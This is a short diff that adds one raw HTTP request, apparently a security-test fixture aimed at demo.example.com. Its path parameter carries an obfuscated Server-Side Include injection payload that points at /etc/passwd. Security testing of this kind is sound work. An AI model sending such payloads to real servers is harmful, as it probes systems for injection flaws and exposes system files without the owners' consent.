@@ -1,0 +1,4 @@
+GET /a?path=<!--%23/*%00*/flastmod%20file%3D"/etc/passwd"--> HTTP/1.1
+Host: demo.example.com
+Connection: close
+
